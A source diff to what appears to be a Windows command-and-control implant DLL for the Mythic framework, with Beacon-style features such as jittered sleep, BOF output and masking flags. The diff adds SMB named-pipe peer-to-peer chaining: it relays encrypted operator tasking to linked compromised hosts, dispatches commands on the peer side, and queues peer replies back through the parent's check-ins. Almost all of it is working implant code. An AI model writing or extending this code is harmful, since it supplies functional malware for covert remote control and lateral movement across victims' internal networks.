@@ -25,12 +25,21 @@
 #include "transport_http.h"   // W3: http_post_response
 #endif
 
+#ifdef SMB_TRANSPORT
+#include "transport_smb.h"     // B1: smb_server_loop / es_smb_process_tasking
+#endif
+
 // ─── Dispatch contract (v1 commands.h carried this; the v2 header set only
 // carries handler prototypes, so the entry points are declared here and
 // defined in core/dispatch.cc) ───
 VOID register_commands(PINSTANCE inst);
 VOID dispatch_command(PINSTANCE inst, const char* cmd_name, BYTE* args, DWORD args_len,
                       BYTE** out_data, DWORD* out_len, BOOL* out_error);
+
+// Delegate relay-frame magic prefix (blueprint smb-p2p-delegate-flow.md;
+// smb.cc — B1 — carries its own identical define). Frames the parent sends
+// over a linked peer's pipe start with 0xFF to distinguish relay traffic.
+#define DELEGATE_RELAY_MAGIC 0xFF
 
 // Jittered alertable idle — core/sleep.cc (P1a spec hard constraint #5:
 // SleepEx(interval + jitter, TRUE)). No v2 header declares it (headers are
@@ -549,6 +558,17 @@ VOID agent_init(PINSTANCE inst, HINSTANCE hDll) {
     inst->BofOutputLen = 0;
     inst->BofOutputCap = 0;
 
+    // P2P state (P1b): peer registry + pending delegate blobs (v1 agent_main
+    // init parity; INSTANCE is zeroed in DllMain but v1 reset these explicitly).
+    inst->LinkedPeerCount = 0;
+    inst->PendingMsgCount = 0;
+    for (int _lp = 0; _lp < ES_MAX_LINKED_PEERS; _lp++) {
+        inst->LinkedPeers[_lp].pipe = NULL;
+        inst->LinkedPeers[_lp].active = FALSE;
+        inst->LinkedPeers[_lp].delegate_checkin_b64 = NULL;
+        inst->LinkedPeers[_lp].delegate_checkin_b64_len = 0;
+    }
+
     // Beacon Gate state (compiled to disabled in P1a; fields stay valid)
     inst->bBeaconGateEnabled = BEACON_GATE_ENABLED;
     inst->bBeaconGateMasking = BEACON_GATE_ENABLED;
@@ -746,22 +766,70 @@ static BYTE* build_get_tasking_msg(PINSTANCE inst, DWORD* msg_len) {
     const char* action = _act;
     DWORD action_len = es_strlen(action);
 
-    // TODO(P1b): drain inst->PendingMsgs into a TLV_TYPE_DELEGATES payload
-    // (ACTION_LINK_ADD/MSG/REMOVE blobs, BE-u32 length-prefixed) so P2P
-    // link traffic piggybacks on the regular get_tasking stream.
+    // P1b delegate drain: collect all pending ACTION_LINK_ADD/MSG/REMOVE blobs
+    // into a single TLV_TYPE_DELEGATES(0x1B) payload, concatenated length-
+    // prefixed: [len32 + blob][len32 + blob]... (wire-contract.md §2.5). The
+    // translator parses these into Mythic's delegates JSON, which auto-creates
+    // the peer callback + edge — no explicit edges field exists on this wire.
+    BYTE* del_buf = NULL;
+    DWORD del_total = 0;
+    if (inst->PendingMsgCount > 0) {
+        for (DWORD i = 0; i < inst->PendingMsgCount; i++)
+            del_total += 4 + inst->PendingMsgs[i].len;
+        del_buf = (BYTE*)es_malloc(inst, del_total);
+        if (del_buf) {
+            DWORD dp = 0;
+            for (DWORD i = 0; i < inst->PendingMsgCount; i++) {
+                DWORD l = inst->PendingMsgs[i].len;
+                pack_be32(del_buf + dp, l);
+                dp += 4;
+                es_memcpy(del_buf + dp, inst->PendingMsgs[i].data, l);
+                dp += l;
+                es_free(inst, inst->PendingMsgs[i].data);
+            }
+            inst->PendingMsgCount = 0;
+            del_total = dp;
+        }
+    }
 
     DWORD total = tlv_size(uuid_len) + tlv_size(action_len);
+    if (del_buf && del_total > 0) total += tlv_size(del_total);
+
     BYTE* buf = (BYTE*)es_malloc(inst, total);
-    if (!buf) return NULL;
+    if (!buf) {
+        if (del_buf) es_free(inst, del_buf);
+        return NULL;
+    }
 
     DWORD pos = 0;
     tlv_pack(buf + pos, TLV_TYPE_UUID, (const BYTE*)inst->Config.uuid, uuid_len);
     pos += tlv_size(uuid_len);
     tlv_pack(buf + pos, TLV_TYPE_COMMAND, (const BYTE*)action, action_len);
     pos += tlv_size(action_len);
+    if (del_buf && del_total > 0) {
+        tlv_pack(buf + pos, TLV_TYPE_DELEGATES, del_buf, del_total);
+        pos += tlv_size(del_total);
+        es_free(inst, del_buf);
+    }
 
     *msg_len = pos;
     return buf;
+}
+
+// Queue a pending action-byte message (LINK_ADD/MSG/REMOVE blob) for the main
+// loop to drain into the next get_tasking as TLV_DELEGATES. Called from
+// cmd_link/cmd_unlink (extern-declared there — headers are frozen).
+void queue_pending_msg(PINSTANCE inst, BYTE* data, DWORD len) {
+    if (inst->PendingMsgCount >= ES_MAX_PENDING_MSGS) {
+        // Drop oldest if full
+        es_free(inst, inst->PendingMsgs[0].data);
+        for (DWORD i = 1; i < inst->PendingMsgCount; i++)
+            inst->PendingMsgs[i - 1] = inst->PendingMsgs[i];
+        inst->PendingMsgCount--;
+    }
+    inst->PendingMsgs[inst->PendingMsgCount].data = data;
+    inst->PendingMsgs[inst->PendingMsgCount].len = len;
+    inst->PendingMsgCount++;
 }
 
 // ─── post_response message for one task result ───
@@ -901,6 +969,69 @@ BOOL send_mythic_msg(PINSTANCE inst, BYTE* payload, DWORD payload_len,
 
     return TRUE;
 }
+
+#ifdef SMB_TRANSPORT
+// ─── P2P peer-side tasking processor (blueprint smb-p2p-delegate-flow.md) ───
+// When THIS agent is the SMB peer, the parent relays delegate frames over the
+// pipe: B1's smb_server_loop strips the DELEGATE_RELAY_MAGIC(0xFF) prefix,
+// base64-decodes and strips the 36-byte UUID prefix, mythic_decrypts with OUR
+// payload key and hands the plaintext TLVs here. We dispatch through the same
+// table the HTTP loop uses and return a plaintext post_response TLV message
+// (B1 encrypts it under the link session key and UUID-prepends/base64s it).
+//
+// BLUEPRINT BUG #4a (uuid adoption): Mythic reassigns the peer's callback UUID
+// at delegate-checkin time. The checkin response arrives here as
+// COMMAND("checkin") + TASKID(new callback uuid) — the peer MUST adopt it into
+// Config.uuid so all future traffic (and the parent's peer table) matches.
+VOID es_smb_process_tasking(PINSTANCE inst, const BYTE* msg, DWORD msg_len,
+                            BYTE** out_resp, DWORD* out_resp_len) {
+    *out_resp = NULL;
+    *out_resp_len = 0;
+    if (!msg || msg_len == 0) return;
+
+    DWORD cmd_name_len = 0;
+    BYTE* cmd_name = tlv_find((BYTE*)msg, msg_len, TLV_TYPE_COMMAND, &cmd_name_len);
+    DWORD task_id_len = 0;
+    BYTE* task_id = tlv_find((BYTE*)msg, msg_len, TLV_TYPE_TASKID, &task_id_len);
+    if (!cmd_name || !task_id) return;
+    DWORD task_data_len = 0;
+    BYTE* task_data = tlv_find((BYTE*)msg, msg_len, TLV_TYPE_DATA, &task_data_len);
+
+    char cmd_buf[64] = {0};
+    if (cmd_name_len < sizeof(cmd_buf))
+        es_memcpy(cmd_buf, (PVOID)cmd_name, cmd_name_len);
+
+    char tid_buf[40] = {0};
+    if (task_id_len < sizeof(tid_buf))
+        es_memcpy(tid_buf, (PVOID)task_id, task_id_len);
+
+    // Delegate checkin response: TASKID carries our newly assigned callback
+    // UUID. Adopt it (blueprint bug #4a) and ack with an empty response.
+    if (cmd_name_len == 7 &&
+        cmd_buf[0]=='c' && cmd_buf[1]=='h' && cmd_buf[2]=='e' && cmd_buf[3]=='c' &&
+        cmd_buf[4]=='k' && cmd_buf[5]=='i' && cmd_buf[6]=='n') {
+        DWORD cp = 0;
+        for (; cp < task_id_len && cp < sizeof(inst->Config.uuid) - 1; cp++)
+            inst->Config.uuid[cp] = tid_buf[cp];
+        inst->Config.uuid[cp] = 0;
+        return;
+    }
+
+    BYTE* out_data = NULL;
+    DWORD out_len = 0;
+    BOOL  out_error = FALSE;
+
+    dispatch_command(inst, cmd_buf, task_data, task_data_len,
+                     &out_data, &out_len, &out_error);
+
+    // ALWAYS respond (even an empty ack) so the parent's relay never hangs —
+    // B1's relay path still produces an empty Mythic-format reply when the
+    // processed response is NULL.
+    *out_resp = build_response_msg(inst, tid_buf, out_data, out_len,
+                                    out_error, out_resp_len);
+    if (out_data) es_free(inst, out_data);
+}
+#endif // SMB_TRANSPORT
 
 // ─── Main tasking loop ───
 VOID agent_main(PINSTANCE inst) {
@@ -1074,10 +1205,133 @@ VOID agent_main(PINSTANCE inst) {
                 tpos = scan;
             }
 
-            // TODO(P1b): delegate relay — v1 forwarded TLV_TYPE_DELEGATES
-            // (ACTION_LINK_MSG) payloads from the tasking response over the
-            // linked SMB peers and queued the replies (ACTION_LINK_MSG via
-            // TLV_DELEGATES piggyback). Port with the SMB transport in P1b.
+            // ── P1b delegate relay (blueprint smb-p2p-delegate-flow.md) ──
+            // The translator packs Mythic's tasking delegates as a
+            // TLV_DELEGATES payload containing ACTION_LINK_MSG(0x06) +
+            // [len32+uuid | len32+base64-msg] pairs — tasking destined for
+            // linked peers. Relay each over the peer's pipe and queue the
+            // (decrypted) reply as an ACTION_LINK_MSG blob for the next
+            // get_tasking drain.
+#ifdef SMB_TRANSPORT
+            {
+                DWORD del_blob_len = 0;
+                BYTE* del_blob = tlv_find(tasks, tasks_len, TLV_TYPE_DELEGATES, &del_blob_len);
+                if (del_blob && del_blob_len > 1 && del_blob[0] == LINK_MSG) {
+                    DWORD dpos = 1;  // skip action byte
+                    while (dpos + 4 < del_blob_len) {
+                        // Parse peer UUID (length-prefixed string)
+                        DWORD uuid_len = ((DWORD)del_blob[dpos] << 24) | ((DWORD)del_blob[dpos+1] << 16) |
+                                         ((DWORD)del_blob[dpos+2] << 8)  | del_blob[dpos+3];
+                        dpos += 4;
+                        if (dpos + uuid_len + 4 > del_blob_len) break;
+                        const char* peer_uuid = (const char*)(del_blob + dpos);
+                        dpos += uuid_len;
+
+                        // Parse message blob (length-prefixed bytes)
+                        DWORD msg_blob_len = ((DWORD)del_blob[dpos] << 24) | ((DWORD)del_blob[dpos+1] << 16) |
+                                              ((DWORD)del_blob[dpos+2] << 8)  | del_blob[dpos+3];
+                        dpos += 4;
+                        if (dpos + msg_blob_len > del_blob_len) break;
+                        const BYTE* msg_blob = del_blob + dpos;
+                        dpos += msg_blob_len;
+
+                        // Match the linked peer. BLUEPRINT BUG #4b (uuid
+                        // adoption fallback): after the peer's delegate
+                        // checkin Mythic reassigns its callback UUID, so an
+                        // exact match against the handshake-time LinkedPeers
+                        // entry may not exist. Fall back to the FIRST active
+                        // peer and adopt the delegate's uuid as its identity.
+                        int match_pi = -1;
+                        int first_active = -1;
+                        for (int pi = 0; pi < ES_MAX_LINKED_PEERS; pi++) {
+                            if (!inst->LinkedPeers[pi].active) continue;
+                            if (first_active < 0) first_active = pi;
+                            DWORD pu_len = es_strlen(inst->LinkedPeers[pi].uuid);
+                            if (pu_len != uuid_len) continue;
+                            BOOL match = TRUE;
+                            for (DWORD ci = 0; ci < pu_len; ci++) {
+                                if (inst->LinkedPeers[pi].uuid[ci] != peer_uuid[ci]) { match = FALSE; break; }
+                            }
+                            if (match) { match_pi = pi; break; }
+                        }
+                        if (match_pi < 0 && first_active >= 0) {
+                            match_pi = first_active;
+                            DWORD cp = 0;
+                            for (DWORD uc = 0; uc < uuid_len && cp < sizeof(inst->LinkedPeers[match_pi].uuid) - 1; uc++)
+                                inst->LinkedPeers[match_pi].uuid[cp++] = (char)peer_uuid[uc];
+                            inst->LinkedPeers[match_pi].uuid[cp] = 0;
+                        }
+                        if (match_pi < 0) continue;
+                        int pi = match_pi;
+
+                        // Forward: prepend DELEGATE_RELAY_MAGIC(0xFF), encrypt
+                        // with OUR payload AES key (= the link session key the
+                        // peer stored at handshake), send over the pipe.
+                        DWORD relay_len = 1 + msg_blob_len;
+                        BYTE* relay_buf = (BYTE*)es_malloc(inst, relay_len);
+                        if (!relay_buf) continue;
+                        relay_buf[0] = DELEGATE_RELAY_MAGIC;
+                        if (msg_blob_len > 0)
+                            es_memcpy(relay_buf + 1, (PVOID)msg_blob, msg_blob_len);
+
+                        BYTE* enc_relay = NULL; DWORD enc_relay_len = 0;
+                        BOOL sent_ok = FALSE;
+                        if (mythic_encrypt(inst, relay_buf, relay_len, &enc_relay, &enc_relay_len) && enc_relay) {
+                            sent_ok = smb_send_frame(inst, inst->LinkedPeers[pi].pipe, enc_relay, enc_relay_len);
+                            es_free(inst, enc_relay);
+                        }
+                        es_free(inst, relay_buf);
+                        if (!sent_ok) continue;
+
+                        // Read the peer's reply (ALWAYS comes — the peer-side
+                        // processor responds even on empty results) and strip
+                        // the link-session-key layer.
+                        BYTE* peer_resp = NULL; DWORD peer_resp_len = 0;
+                        smb_recv_frame(inst, inst->LinkedPeers[pi].pipe, &peer_resp, &peer_resp_len);
+                        if (!peer_resp || peer_resp_len == 0) {
+                            if (peer_resp) es_free(inst, peer_resp);
+                            continue;
+                        }
+                        BYTE* dec_resp = NULL; DWORD dec_resp_len = 0;
+                        if (!mythic_decrypt(inst, peer_resp, peer_resp_len, &dec_resp, &dec_resp_len) || !dec_resp) {
+                            es_free(inst, peer_resp);
+                            continue;
+                        }
+                        es_free(inst, peer_resp);
+
+                        // Track the peer's CURRENT uuid (TLV_UUID in its
+                        // response): after the peer adopted its new callback
+                        // uuid (bug #4a) its replies carry the new identity —
+                        // update the peer table so future delegates match.
+                        DWORD resp_uuid_len = 0;
+                        BYTE* resp_uuid = tlv_find(dec_resp, dec_resp_len, TLV_TYPE_UUID, &resp_uuid_len);
+                        if (resp_uuid && resp_uuid_len > 0 &&
+                            resp_uuid_len < sizeof(inst->LinkedPeers[pi].uuid)) {
+                            DWORD cp = 0;
+                            for (DWORD uc = 0; uc < resp_uuid_len && cp < sizeof(inst->LinkedPeers[pi].uuid) - 1; uc++)
+                                inst->LinkedPeers[pi].uuid[cp++] = (char)resp_uuid[uc];
+                            inst->LinkedPeers[pi].uuid[cp] = 0;
+                        }
+
+                        // Queue ACTION_LINK_MSG response for the next
+                        // get_tasking drain (same TLV_DELEGATES piggyback as
+                        // LINK_ADD): action | len32+uuid | len32+msg_blob.
+                        DWORD action_msg_len = 1 + 4 + uuid_len + 4 + dec_resp_len;
+                        BYTE* action_msg = (BYTE*)es_malloc(inst, action_msg_len);
+                        if (action_msg) {
+                            DWORD ap = 0;
+                            action_msg[ap++] = LINK_MSG;
+                            pack_be32(action_msg + ap, uuid_len); ap += 4;
+                            es_memcpy(action_msg + ap, (PVOID)peer_uuid, uuid_len); ap += uuid_len;
+                            pack_be32(action_msg + ap, dec_resp_len); ap += 4;
+                            es_memcpy(action_msg + ap, dec_resp, dec_resp_len); ap += dec_resp_len;
+                            queue_pending_msg(inst, action_msg, ap);
+                        }
+                        es_free(inst, dec_resp);
+                    }
+                }
+            }
+#endif // SMB_TRANSPORT
         }
 
         if (tasks) es_free(inst, tasks);
@@ -1088,9 +1342,10 @@ VOID agent_main(PINSTANCE inst) {
 #endif // HTTP_TRANSPORT
 
 #ifdef SMB_TRANSPORT
-    // TODO(P1b): SMB P2P path — port smb_server_loop (blocking named-pipe
-    // serve loop: link handshake + encrypted peer tasking) from
-    // v1-reference/src/transport/smb.cc, running until inst->Running == FALSE.
+    // P1b SMB P2P path — blocking named-pipe serve loop (B1's src/transport/
+    // smb.cc): link handshake + encrypted peer tasking via
+    // es_smb_process_tasking, until inst->Running == FALSE.
+    smb_server_loop(inst);
 #endif
 
     if (inst->ExitFunc == 1) {
@@ -1155,9 +1410,11 @@ BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {
 //   parse_config (v1 layout, http+smb tails); agent_init (v1-final Base-from-
 //   PE-headers shape, SALT_RETAIN, BeaconInfo allocatedMemory preserve);
 //   tlv_pack/tlv_size/pack_be32; wrap_with_uuid; build_checkin_msg;
-//   build_get_tasking_msg (delegates TODO P1b); build_response_msg;
+//   build_get_tasking_msg (P1b: delegates drain implemented); build_response_msg;
 //   send_mythic_msg envelope; agent_main loop (killdate, 6x5s checkin retry,
-//   reconnect path, task triple iteration, alertable idle); _agent_thread.
+//   reconnect path, task triple iteration, delegate relay with uuid-adoption
+//   fallback, alertable idle); es_smb_process_tasking (P1b peer-side
+//   processor, uuid adoption on delegate checkin); _agent_thread.
 // TRIMMED: guardrails_check call (was NOT #ifdef-gated at the call site in
 //   v1 agent_main; guardrails.cc/evasion headers are not in the P1a tree —
 //   deleted. pre_sleep_seconds is still parsed to keep the blob layout
